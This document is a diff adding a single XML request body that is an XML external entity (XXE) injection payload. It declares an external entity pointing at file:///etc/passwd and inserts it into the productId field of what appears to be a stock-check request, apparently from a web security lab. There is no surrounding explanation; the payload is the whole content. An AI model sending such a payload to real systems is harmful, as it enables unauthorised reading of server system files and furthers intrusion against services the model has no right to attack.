@@ -1,0 +1,6 @@
+<?xml version="1.0" encoding="UTF-8"?>
+<!DOCTYPE stockCheck [<!ENTITY cheese SYSTEM "file:///etc/passwd">]>
+<stockCheck>
+    <productId>&cheese;</productId>
+    <storeId>1</storeId>
+</stockCheck>
